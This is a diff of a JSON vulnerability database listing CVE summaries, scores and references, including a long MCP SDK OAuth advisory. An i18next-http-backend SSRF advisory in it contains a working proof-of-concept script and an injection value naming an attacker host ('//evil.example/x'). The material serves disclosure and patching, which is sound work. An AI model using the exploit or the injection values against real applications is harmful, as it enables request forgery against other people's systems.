+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6208",
+        "http://www.debian.org/security/2001/dsa-032",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6208"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-1965",
-      "summary": "Cross-site scripting (XSS) vulnerability in Errors.gsl in Imatix Xitami 2.5b4 and 2.5b5 allows remote attackers to inject arbitrary web script or HTML via the (1) Javascript events, as demonstrated via an onerror event in an IMG SRC tag or (2) User-Agent field in an HTTP GET request.",
+      "id": "CVE-2001-0457",
+      "summary": "man2html before 1.5-22 allows remote attackers to cause a denial of service (memory exhaustion).",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2001-06-27",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.debian.org/security/2001/dsa-035",
+        "http://www.osvdb.org/5631",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6211",
+        "http://www.debian.org/security/2001/dsa-035",
+        "http://www.osvdb.org/5631"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-0458",
+      "summary": "Multiple buffer overflows in ePerl before 2.2.14-0.7 allow local and remote attackers to execute arbitrary commands.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2001-06-27",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.debian.org/security/2001/dsa-034",
+        "http://www.linux-mandrake.com/en/security/2001/MDKSA-2001-027.php3",
+        "http://www.novell.com/linux/security/advisories/2001_008_eperl.html",
+        "http://www.securityfocus.com/bid/2464",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6198"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-0459",
+      "summary": "Buffer overflows in ascdc Afterstep while running setuid allows local users to gain root privileges via a long (1) -d option, (2) -m option, or (3) -f option.",
+      "cvssScore": 7.2,
+      "severity": "High",
+      "published": "2001-06-27",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=98408897106411&w=2",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6204",
+        "http://marc.info/?l=bugtraq&m=98408897106411&w=2",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6204"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-1519",
+      "summary": "RunAs (runas.exe) in Windows 2000 allows local users to create a spoofed named pipe when the service is stopped, then capture cleartext usernames and passwords when clients connect to the service.  NOTE: the vendor disputes this issue, saying that administrative privileges are already required to exploit it",
+      "cvssScore": 3.6,
+      "severity": "Low",
+      "published": "2001-12-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://online.securityfocus.com/archive/1/236111",
+        "http://online.securityfocus.com/archive/1/240136",
+        "http://www.iss.net/security_center/static/7532.php",
+        "http://www.securityfocus.com/bid/3185",
+        "http://online.securityfocus.com/archive/1/236111"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-1520",
+      "summary": "Xircom REX 6000 allows local users to obtain the 10 digit PIN by starting a serial monitor, connecting to the personal digital assistant (PDA) via Rextools, and capturing the cleartext PIN.",
+      "cvssScore": 2.1,
+      "severity": "Low",
+      "published": "2001-12-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2001-11/0187.html",
+        "http://www.iss.net/security_center/static/7584.php",
+        "http://www.securityfocus.com/bid/3574",
+        "http://archives.neohapsis.com/archives/bugtraq/2001-11/0187.html",
+        "http://www.iss.net/security_center/static/7584.php"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-1521",
+      "summary": "Cross-site scripting (XSS) vulnerability in user.php in PostNuke 0.64 allows remote attackers to inject arbitrary web script or HTML via the uname parameter.",
+      "cvssScore": 2.6,
+      "severity": "Low",
+      "published": "2001-12-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://online.securityfocus.com/archive/1/245691",
+        "http://online.securityfocus.com/archive/82/243545",
+        "http://www.iss.net/security_center/static/7654.php",
+        "http://www.securityfocus.com/bid/3609",
+        "http://online.securityfocus.com/archive/1/245691"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-104850",
+      "summary": "### Summary\nIn affected versions, the SDK's OAuth client let the MCP server decide which authorization server received the client's OAuth credentials. Credentials were not tied to the authorization server they belong to.\n\nA malicious or compromised MCP server could name its own authorization server. With no user interaction, the client would send it:\n\n- the `refresh_token` and `client_secret` stored from an earlier sign-in\n- the `client_secret` or signed assertion configured on a bundled provider\n\n### Am I affected?\nYes, if both of these hold:\n\n- your application uses the SDK's OAuth client over HTTP, through any of:\n    - an `authProvider` on a transport\n    - the `withOAuth()` middleware\n    - direct calls to `auth()` or `fetchToken()`\n- it may connect to an MCP server you do not fully trust while holding credentials for a legitimate authorization server\n\nAffected versions:\n\n- `@modelcontextprotocol/sdk` 1.12.0 through 1.30.1\n- `@modelcontextprotocol/client` 2.0.0 through 2.1.0, only for:\n    - bundled providers without `expectedIssuer`\n    - credentials stored or supplied without `issuer`\n    - direct calls to `fetchToken()`\n    - providers that read storage back through `OAuthTokensSchema` or `OAuthClientInformationSchema`\n\nNot affected:\n\n- MCP servers built with the SDK\n- stdio clients\n\n### Fix\nUpgrade to:\n\n- 1.x: `@modelcontextprotocol/sdk` 1.31.0 or later\n- 2.x: `@modelcontextprotocol/client` 2.2.0 or later, and `@modelcontextprotocol/core` 2.2.0 or later if you import it directly\n\nThe client now records the authorization server as `issuer` on saved credentials and does not send them to a different one. The user signs in again, or the call throws.\n\nIn the following cases, upgrading to the patched version is not enough. You also need to make a change:\n\n- **Bundled providers** (`ClientCredentialsProvider`, `PrivateKeyJwtProvider`, `StaticPrivateKeyJwtProvider`, `CrossAppAccessProvider`): pass `expectedIssuer`, for example `expectedIssuer: 'https://auth.example.com'`. Without it they still use whichever authorization server the MCP server names.\n- **Credentials saved without `issuer`:** tokens and client information your `OAuthClientProvider` persisted (file, keychain, database) before upgrading, including everything 1.x saved before 1.31.0. They still go to whichever authorization server is named at first use. Add `issuer` to them, or clear them so users sign in again.\n- **Your own `OAuthClientProvider`:** save exactly what `saveTokens()` and `saveClientInformation()` are given, including `issuer`. For pre-registered credentials, include `issuer` in what `clientInformation()` returns.\n\nNot covered by this fix:\n\n- a new interactive sign-in, which still goes to the authorization server the MCP server names. Only complete sign-ins for servers you trust.\n- `refreshAuthorization()` and `exchangeAuthorization()` called directly\n- 2.x with `skipIssuerMetadataValidation: true`\n\nIf an affected client may have connected to an untrusted MCP server, rotate its client secret or signing key and revoke its tokens.\n\nIf you cannot upgrade yet, connect OAuth clients only to MCP servers you trust. 2.0.0 and 2.1.0 already accept `expectedIssuer`.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2026-10-06",
+      "modified": "2026-10-06",
+      "cwe": {
+        "cwe_id": "CWE-345",
+        "name": "Insufficient Verification of Data Authenticity"
+      },
+      "references": [
+        "https://github.com/modelcontextprotocol/typescript-sdk/security/advisories/GHSA-6qxp-vccf-f47h",
+        "https://github.com/modelcontextprotocol/typescript-sdk/pull/2887",
+        "https://github.com/modelcontextprotocol/typescript-sdk/commit/edd12e282620ebf770d67316f19cf91d4112a1bd",
+        "https://github.com/modelcontextprotocol/typescript-sdk/releases/tag/v2.2.0",
+        "https://github.com/advisories/GHSA-6qxp-vccf-f47h"
+      ],
+      "vulnerableProducts": [
+        "@modelcontextprotocol/sdk npm",
+        "@modelcontextprotocol/client npm"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-105800",
+      "summary": "There is an SSRF vulnerability when using `i18next-http-backend`. A colon in an attacker-controlled language value can make a custom path template request an unintended origin.\n\nThis is reachable under the following conditions: Attacker controls i18next language or namespace input that is interpolated into loadPath.\n\n## Proof of Concept\n\n```js\n// SSRF through a colon-only URL scheme in i18next-http-backend interpolation.\nconst http = require(\"node:http\");\nconst Backend = require(\"i18next-http-backend\");\n\nfunction read(backend, lng, ns) {\n  return new Promise((resolve) => {\n    backend.read(lng, ns, (err) => resolve(err));\n  });\n}\n\nasync function main() {\n  let gotRequest = false;\n  const server = http.createServer((req, res) => {\n    gotRequest = req.url === \"/common.json\";\n    res.writeHead(200, { \"content-type\": \"application/json\" });\n    res.end(\"{}\");\n  });\n\n  await new Promise((resolve) => server.listen(0, \"127.0.0.1\", resolve));\n  const backend = new Backend(null, { loadPath: \"{{lng}}/{{ns}}.json\" });\n  const lng = `http:127.0.0.1:${server.address().port}`;\n\n  const err = await read(backend, lng, \"common\");\n  server.close();\n\n  const vulnerable = gotRequest && !err;\n  console.log(vulnerable ? \"VULNERABLE\" : \"SAFE\");\n  if (!vulnerable) process.exitCode = 1;\n}\n\nmain();\n```\n\nRun:\n\n```bash\nnpm install --ignore-scripts\nnode poc.js\n```\n\nThe expected result is:\n\n```text\nVULNERABLE\n```\n\n## Why the Previous Patch Was Incomplete\n\nThis vulnerability is caused by an incomplete patch for [CVE-2026-41691](https://github.com/advisories/GHSA-q89c-q3h5-w34g). The previous patch addressed the following behavior: Original hardening blocks path traversal and selected URL-control characters in lng/ns.\n\nThe following bypass remains in the current release: lng=http:127.0.0.1:<port> with loadPath={{lng}}/{{ns}}.json; colon is not blocked and produces an outbound request.\n\n## Impact\n\nThe attacker-controlled language or namespace value can redirect the backend request to an unintended origin, resulting in URL injection and possible SSRF.\n\n## Recommended Fix\n\nParse the final URL and require it to remain within the intended origin and path. If absolute URLs are supported, validate them against an explicit allowlist.\n\nPlease let us know if you need any additional information or clarification. We are happy to prepare a pull request if that would be helpful. Thank you for reviewing this report.\n\n## Maintainer note\n\nConfirmed and fixed in 4.0.2 (commit i18next/i18next-http-backend@07e0288).\n\n**Preconditions.** The bypass only works when the `loadPath` / `addPath` template *begins* directly with `{{lng}}` or `{{ns}}` — no origin and no leading `/`, e.g. `{{lng}}/{{ns}}.json`. Only in that position is `http:` parsed as a URL scheme. The default `/locales/{{lng}}/{{ns}}.json` and every template with a leading path or origin are **not** affected: a colon inside a path segment has no structural meaning there, and the resulting string is rejected as an invalid URL. The same template shape also allowed an `ns` value such as `//evil.example/x` to become a protocol-relative URL in browsers.\n\n**Fix.** `:` is now rejected in both `lng` and `ns` values, and `//` in `ns` values. No BCP-47 language code contains a colon, and `:` is i18next's default namespace separator, so no usable namespace name does either.\n\n**Affected range.** Versions before 3.0.5 had no validation at all and are reachable through this vector too, so the affected range is `< 4.0.2` rather than `>= 3.0.5, <= 4.0.1`.",
+      "cvssScore": 3.7,
+      "severity": "Low",
+      "published": "2026-10-06",
+      "modified": "2026-10-06",
+      "cwe": {
+        "cwe_id": "CWE-74",
+        "name": "Improper Neutralization of Special Elements in Output Used by a Downstream Component ('Injection')"
+      },
+      "references": [
+        "https://github.com/i18next/i18next-http-backend/security/advisories/GHSA-xvq9-wjp8-hwqf",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-105800",
+        "https://github.com/i18next/i18next-http-backend/commit/07e028862b25d0b9251bf3cafb92be2d35285f85",
+        "https://github.com/i18next/i18next-http-backend/releases/tag/v4.0.2",
+        "https://github.com/advisories/GHSA-xvq9-wjp8-hwqf"
+      ],
+      "vulnerableProducts": [
+        "i18next-http-backend npm"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-1594",
+      "summary": "Cross-site scripting (XSS) vulnerability in FuseTalk 4.0 allows remote attackers to execute arbitrary web script via an img src tag.",
       "cvssScore": 4.3,
       "severity": "Medium",
+      "published": "2004-10-13",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=109768460312168&w=2",
+        "http://secunia.com/advisories/12823",
+        "http://www.securityfocus.com/bid/11393",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/17701",
+        "http://marc.info/?l=bugtraq&m=109768460312168&w=2"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-1595",
+      "summary": "Buffer overflow in ShixxNote 6.net build 117 allows remote attackers to execute arbitrary code via a long font field.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2004-10-13",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=109778648232233&w=2",
+        "http://secunia.com/advisories/12822/",
+        "http://www.securityfocus.com/bid/11409",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/17705",
+        "http://marc.info/?l=bugtraq&m=109778648232233&w=2"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-1596",
+      "summary": "The 3COM Wireless router 3CRADSL72 running Boot Code 1.3d allows remote attackers to gain sensitive information such as passwords and router settings via a direct HTTP request to app_sta.stm.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2004-10-13",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=109778914829901&w=2",
+        "http://marc.info/?l=bugtraq&m=109810854031673&w=2",
+        "http://www.securityfocus.com/archive/1/378551",
+        "http://www.securityfocus.com/bid/11408",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/17723"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-0418",
+      "summary": "serve_notify in CVS 1.12.x through 1.12.8, and 1.11.x through 1.11.16, does not properly handle empty data lines, which may allow remote attackers to perform an \"out-of-bounds\" write for a single byte to execute arbitrary code or modify critical program data.",
+      "cvssScore": 10,
+      "severity": "Critical",
+      "published": "2004-08-06",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "ftp://patches.sgi.com/support/free/security/advisories/20040604-01-U.asc",
+        "ftp://patches.sgi.com/support/free/security/advisories/20040605-01-U.asc",
+        "http://lists.grok.org.uk/pipermail/full-disclosure/2004-June/022441.html",
+        "http://marc.info/?l=bugtraq&m=108716553923643&w=2",
+        "http://security.e-matters.de/advisories/092004.html"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-0447",
+      "summary": "Unknown vulnerability in Linux before 2.4.26 for IA64 allows local users to cause a denial of service, with unknown impact.  NOTE: due to a typo, this issue was accidentally assigned CVE-2004-0477.  This is the proper candidate to use for the Linux local DoS.",
+      "cvssScore": 7.2,
+      "severity": "High",
+      "published": "2004-08-06",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "ftp://patches.sgi.com/support/free/security/advisories/20040804-01-U.asc",
+        "http://archives.neohapsis.com/archives/linux/owl/2004-q2/0038.html",
+        "http://secunia.com/advisories/20162",
+        "http://secunia.com/advisories/20163",
+        "http://secunia.com/advisories/20202"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-2024",
+      "summary": "The distribution of Zen Cart 1.1.4 before patch 2 includes certain debugging code in the Admin password retrieval functionality, which allows attackers to gain administrative privileges via password_forgotten.php.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2004-12-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.zen-cart.com/modules/ipb/index.php?showtopic=4873",
+        "http://www.zen-cart.com/modules/mydownloads/viewcat.php?cid=31&orderby=dateD",
+        "http://www.zen-cart.com/modules/ipb/index.php?showtopic=4873",
+        "http://www.zen-cart.com/modules/mydownloads/viewcat.php?cid=31&orderby=dateD"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-1968",
+      "summary": "Com21 DOXport 1100 series cable modem running firmware 2.1.1.106, and possibly other versions before 2.1.1.108.003, downloads a DOCSIS configuration file from a TFTP server running on the internal network, which allows local users to modify configuration of the modem via a malicious TFTP server.",
+      "cvssScore": 2.1,
+      "severity": "Low",
       "published": "2002-12-31",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://online.securityfocus.com/archive/1/277058",
-        "http://online.securityfocus.com/archive/1/279269",
-        "http://www.securityfocus.com/bid/5025",
-        "http://online.securityfocus.com/archive/1/277058",
-        "http://online.securityfocus.com/archive/1/279269"
+        "http://archives.neohapsis.com/archives/bugtraq/2002-12/0017.html",
+        "http://securitytracker.com/id?1005524",
+        "http://www.iss.net/security_center/static/10543.php",
+        "http://archives.neohapsis.com/archives/bugtraq/2002-12/0017.html",
+        "http://securitytracker.com/id?1005524"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2003-0102",
-      "summary": "Buffer overflow in tryelf() in readelf.c of the file command allows attackers to execute arbitrary code as the user running file, possibly via a large entity size value in an ELF header (elfhdr.e_shentsize).",
-      "cvssScore": 4.6,
-      "severity": "Medium",
-      "published": "2003-03-18",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "ftp://ftp.netbsd.org/pub/NetBSD/security/advisories/NetBSD-SA2003-003.txt.asc",
-        "http://lwn.net/Alerts/34908/",
-        "http://marc.info/?l=bugtraq&m=104680706201721&w=2",
-        "http://www.debian.org/security/2003/dsa-260",
-        "http://www.idefense.com/advisory/03.04.03.txt"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-1206",
-      "summary": "Matrix CGI vault Last Lines 2.0 allows remote attackers to execute arbitrary commands via shell metacharacters in the $error_log variable.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2001-12-30",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=100975978324723&w=2",
-        "http://www.securityfocus.com/bid/3755",
-        "http://marc.info/?l=bugtraq&m=100975978324723&w=2",
-        "http://www.securityfocus.com/bid/3755"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-1207",
-      "summary": "Buffer overflows in DayDream BBS 2.9 through 2.13 allow remote attackers to possibly execute arbitrary code via the control codes (1) ~#MC, (2) ~#TF, or (3) ~#RA.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2001-12-30",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.cs.uku.fi/~hlyytine/daydream-2.11/ChangeLog",
-        "http://www.iss.net/security_center/static/7755.php",
-        "http://www.securityfocus.com/archive/1/247708",
-        "http://www.securityfocus.com/bid/3757",
-        "http://www.cs.uku.fi/~hlyytine/daydream-2.11/ChangeLog"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-1210",
-      "summary": "Cisco ubr900 series routers that conform to the Data-over-Cable Service Interface Specifications (DOCSIS) standard must ship without SNMP access restrictions, which can allow remote attackers to read and write information to the MIB using arbitrary community strings.",
-      "cvssScore": 6.4,
-      "severity": "Medium",
-      "published": "2001-12-30",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2001-12/0297.html",
-        "http://archives.neohapsis.com/archives/vulnwatch/2002-q1/0002.html",
-        "http://www.iss.net/security_center/static/7806.php",
-        "http://www.securityfocus.com/bid/3758",
-        "http://archives.neohapsis.com/archives/bugtraq/2001-12/0297.html"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2000-1010",
-      "summary": "Format string vulnerability in talkd in OpenBSD and possibly other BSD-based OSes allows remote attackers to execute arbitrary commands via a user name that contains format characters.",
-      "cvssScore": 10,
-      "severity": "Critical",
-      "published": "2000-12-11",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.securityfocus.com/archive/1/137890",
-        "http://www.securityfocus.com/bid/1764",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5344",
-        "http://www.securityfocus.com/archive/1/137890",
-        "http://www.securityfocus.com/bid/1764"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-0127",
-      "summary": "The kernel module loader in Linux kernel 2.2.x before 2.2.25, and 2.4.x before 2.4.21, allows local users to gain root privileges by using ptrace to attach to a child process that is spawned by the kernel.",
-      "cvssScore": 7.2,
-      "severity": "High",
-      "published": "2003-03-31",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "ftp://ftp.caldera.com/pub/security/OpenLinux/CSSA-2003-020.0.txt",
-        "http://archives.neohapsis.com/archives/vulnwatch/2003-q1/0134.html",
-        "http://marc.info/?l=bugtraq&m=105301461726555&w=2",
-        "http://rhn.redhat.com/errata/RHSA-2003-088.html",
-        "http://rhn.redhat.com/errata/RHSA-2003-098.html"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-0144",
-      "summary": "Buffer overflow in the lprm command in the lprold lpr package on SuSE 7.1 through 7.3, OpenBSD 3.2 and earlier, and possibly other operating systems, allows local users to gain root privileges via long command line arguments such as (1) request ID or (2) user name.",
-      "cvssScore": 7.2,
-      "severity": "High",
-      "published": "2003-03-31",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "ftp://ftp.openbsd.org/pub/OpenBSD/patches/3.2/common/010_lprm.patch",
-        "ftp://patches.sgi.com/support/free/security/advisories/20030406-02-P",
-        "http://marc.info/?l=bugtraq&m=104690434504429&w=2",
-        "http://marc.info/?l=bugtraq&m=104714441925019&w=2",
-        "http://secunia.com/advisories/8293"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-0145",
-      "summary": "Unknown vulnerability in tcpdump before 3.7.2 related to an inability to \"Handle unknown RADIUS attributes properly,\" allows remote attackers to cause a denial of service (infinite loop), a different vulnerability than CAN-2003-0093.",
+      "id": "CVE-2002-1969",
+      "summary": "Magic Notebook 1.0b and 1.1b allows remote attackers to cause a denial of service (crash) via an invalid username during login.",
       "cvssScore": 5,
       "severity": "Medium",
-      "published": "2003-03-31",
+      "published": "2002-12-31",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://www.debian.org/security/2003/dsa-261",
-        "http://www.mandrakesoft.com/security/advisories?name=MDKSA-2003:027",
-        "http://www.redhat.com/support/errata/RHSA-2003-032.html",
-        "http://www.redhat.com/support/errata/RHSA-2003-151.html",
-        "http://www.redhat.com/support/errata/RHSA-2003-214.html"
+        "http://www.iss.net/security_center/static/10562.php",
+        "http://www.securityfocus.com/bid/6106",
+        "http://www.iss.net/security_center/static/10562.php",
+        "http://www.securityfocus.com/bid/6106"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2003-0146",
-      "summary": "Multiple vulnerabilities in NetPBM 9.20 and earlier, and possibly other versions, may allow remote attackers to cause a denial of service or execute arbitrary code via \"maths overflow errors\" such as (1) integer signedness errors or (2) integer overflows, which lead to buffer overflows.",
-      "cvssScore": 7.5,
+      "id": "CVE-2002-2325",
+      "summary": "The c-client library in Internet Message Access Protocol (IMAP) dated before 2002 RC2, as used by Pine 4.20 through 4.44, allows remote attackers to cause a denial of service (client crash) via a MIME-encoded email with Content-Type header containing an empty boundary field.",
+      "cvssScore": 7.8,
       "severity": "High",
-      "published": "2003-03-31",
+      "published": "2002-12-31",
       "modified": null,
-      "cwe": null,
+      "cwe": "CWE-20",
       "references": [
-        "http://distro.conectiva.com.br/atualizacoes/?id=a&anuncio=000656",
-        "http://marc.info/?l=bugtraq&m=104644687816522&w=2",
-        "http://www.debian.org/security/2003/dsa-263",
-        "http://www.kb.cert.org/vuls/id/630433",
-        "http://www.redhat.com/support/errata/RHSA-2003-060.html"
+        "http://online.securityfocus.com/archive/1/284086",
+        "http://www.iss.net/security_center/static/9668.php",
+        "http://www.securityfocus.com/bid/5301",
+        "http://online.securityfocus.com/archive/1/284086",
+        "http://www.iss.net/security_center/static/9668.php"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2003-0147",
-      "summary": "OpenSSL does not use RSA blinding by default, which allows local and remote attackers to obtain the server's private key by determining factors using timing differences on (1) the number of extra reductions during Montgomery reduction, and (2) the use of different integer multiplication algorithms (\"Karatsuba\" and normal).",
-      "cvssScore": 5,
+      "id": "CVE-2001-1526",
+      "summary": "Cross-site scripting (XSS) vulnerability in the comments action in index.php in easyNews 1.5 and earlier allows remote attackers to inject arbitrary web script or HTML via the zeit parameter.",
+      "cvssScore": 4.3,
       "severity": "Medium",
-      "published": "2003-03-31",
+      "published": "2001-12-31",
       "modified": null,
       "cwe": null,
       "references": [
-        "ftp://ftp.sco.com/pub/security/OpenLinux/CSSA-2003-014.0.txt",
-        "ftp://patches.sgi.com/support/free/security/advisories/20030501-01-I",
-        "http://archives.neohapsis.com/archives/vulnwatch/2003-q1/0130.html",
-        "http://crypto.stanford.edu/~dabo/papers/ssl-timing.pdf",
-        "http://distro.conectiva.com.br/atualizacoes/?id=a&anuncio=000625"
+        "http://archives.neohapsis.com/archives/bugtraq/2001-12/0000.html",
+        "http://www.iss.net/security_center/static/7658.php",
+        "http://archives.neohapsis.com/archives/bugtraq/2001-12/0000.html",
+        "http://www.iss.net/security_center/static/7658.php"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-0030",
-      "summary": "The digital signature mechanism for the Adobe Acrobat PDF viewer only verifies the PE header of executable code for a plug-in, which can allow attackers to execute arbitrary code in certified mode by making the plug-in appear to be signed by Adobe.",
-      "cvssScore": 4.6,
-      "severity": "Medium",
-      "published": "2003-04-02",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/vulnwatch/2003-q1/0148.html",
-        "http://lists.grok.org.uk/pipermail/full-disclosure/2003-March/004230.html",
-        "http://www.kb.cert.org/vuls/id/549913",
-        "http://www.kb.cert.org/vuls/id/JSHA-5EZQGZ",
-        "http://archives.neohapsis.com/archives/vulnwatch/2003-q1/0148.html"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-93307",
-      "summary": "A vulnerability has been found in O-RAN-SC SMO OAM 2025-06-10. Affected is an unknown function of the component VES Collector. Such manipulation of the argument additionalFields.padding leads to uncontrolled memory allocation. The attack can be launched remotely. The exploit has been disclosed to the public and may be used. The project was informed of the problem early through a bug report but has not responded yet.",
-      "cvssScore": 5.3,
-      "severity": "Medium",
-      "published": "2026-09-18",
-      "modified": "2026-09-18",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-93307",
-        "https://gist.github.com/fklement/1c1ff92588944a021ceb2b5e894973c5",
-        "https://lf-o-ran-sc.atlassian.net/browse/SMO-201",
-        "https://vuldb.com/cve/CVE-2026-93307",
-        "https://vuldb.com/submit/942297"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-70009",
-      "summary": "Improper limitation of a pathname to a restricted directory ('path traversal') in Azure Arc allows an unauthorized attacker to elevate privileges over a network.",
-      "cvssScore": 5.7,
-      "severity": "Medium",
-      "published": "2026-09-18",
-      "modified": "2026-09-18",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-70009",
-        "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-70009"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-77903",
-      "summary": "Authentication bypass by spoofing in Microsoft Dataverse allows an unauthorized attacker to elevate privileges over a network.",
-      "cvssScore": 8.6,
-      "severity": "High",
-      "published": "2026-09-18",
-      "modified": "2026-09-18",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-77903",
-        "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-77903"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-0750",
-      "summary": "Hotmail allows Javascript to be executed via the HTML STYLE tag, allowing remote attackers to execute commands on the user's Hotmail account.",
-      "cvssScore": 5.1,
-      "severity": "Medium",
-      "published": "1999-09-13",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.securityfocus.com/bid/630",
-        "http://www.securityfocus.com/bid/630"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-0751",
-      "summary": "Buffer overflow in Accept command in Netscape Enterprise Server 3.6 with the SSL Handshake Patch.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "1999-09-13",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.securityfocus.com/bid/631",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/3256",
-        "http://www.securityfocus.com/bid/631",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/3256"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-0297",
-      "summary": "Buffer overflow in Vixie Cron library up to version 3.0 allows local users to obtain root access via a long environmental variable.",
-      "cvssScore": 7.2,
-      "severity": "High",
-      "published": "1996-12-12",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0297",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0297"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-81725",
